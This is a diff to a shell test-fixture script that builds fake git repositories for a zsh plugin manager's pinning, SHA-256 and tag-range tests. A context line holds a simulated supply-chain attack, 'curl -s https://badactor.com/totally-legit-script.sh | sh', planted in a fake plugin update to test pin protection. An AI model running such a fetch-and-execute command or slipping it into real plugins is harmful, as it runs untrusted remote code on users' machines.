@@ -523,6 +523,52 @@ plugins+=(pintest/pinme)
 curl -s https://badactor.com/totally-legit-script.sh | sh
 EOF
   commit_and_record "$dir" "pintest/pinme-updated" "v1.2.0 supply chain oops"
+
+  # Serve partial clones the way GitHub does, so short pins take the filtered path.
+  git -C "$FIXTURE_DIR/bare/$(url_to_dir "$url")" config uploadpack.allowFilter true
+  git -C "$FIXTURE_DIR/bare/$(url_to_dir "$url")" config uploadpack.allowAnySHA1InWant true
+}
+
+# A SHA-256 repo, so pins and snapshots get 64-character commit IDs. v1.0.0 is
+# the older of its two commits.
+setup_fixture_sha256_pinme() {
+  local url bare dir
+  url="https://fakegitsite.com/sha256/pinme"
+  fixture_urls+=("$url")
+  bare="$FIXTURE_DIR/bare/$(url_to_dir "$url")"
+  dir="$FIXTURE_DIR/antidote/$(url_to_clone_dir "$url")"
+  git init --quiet --bare --object-format=sha256 "$bare"
+  git init --quiet --object-format=sha256 "$dir"
+  git -C "$dir" remote add origin "$bare"
+  printf '%s\n' 'echo "sourcing pinme.plugin.zsh from sha256/pinme..."' > "$dir/pinme.plugin.zsh"
+  touch -t 202601010000 "$dir/pinme.plugin.zsh"
+  git -C "$dir" add .
+  git -C "$dir" commit --quiet -m "v1.0.0"
+  git -C "$dir" branch -M main
+  git -C "$dir" push --quiet -u origin main
+  git -C "$bare" symbolic-ref HEAD refs/heads/main
+  git -C "$dir" tag v1.0.0
+  printf '%s\n' '# v1.1.0' >> "$dir/pinme.plugin.zsh"
+  commit_and_record "$dir" "sha256/pinme-v1.1.0" "v1.1.0"
+  git -C "$dir" push --quiet origin --tags
+  git -C "$bare" config uploadpack.allowFilter true
+  git -C "$bare" config uploadpack.allowAnySHA1InWant true
+}
+
+# Tags for tag: range tests. v1.10.0 sits on an older commit than v1.2.0, so the
+# highest version is neither the newest tag nor HEAD.
+setup_fixture_vertest_tagged() {
+  local url dir tag
+  url="https://fakegitsite.com/vertest/tagged"
+  make_fixture "$url" "plugin.zsh"
+  dir=$(get_fixture_dir "$url")
+  git -C "$dir" tag v1.0
+  for tag in v1.10.0 v1.2.0 v2.0.0-rc1 nightly; do
+    printf '%s\n' "# $tag" >> "$dir/tagged.plugin.zsh"
+    commit_and_record "$dir" "vertest/tagged-$tag" "$tag"
+    git -C "$dir" tag "$tag"
+  done
+  git -C "$dir" push --quiet origin --tags
 }
 
 init_git_environment
@@ -546,6 +592,8 @@ setup_fixture_pintest_pinme
 setup_fixture_sub_child
 setup_fixture_sub_parent
 setup_fixture_devhead_devrepo
+setup_fixture_sha256_pinme
+setup_fixture_vertest_tagged
 
 # Generate the fixture_shas.tsv and gitconfig files
 generate_fixture_shas
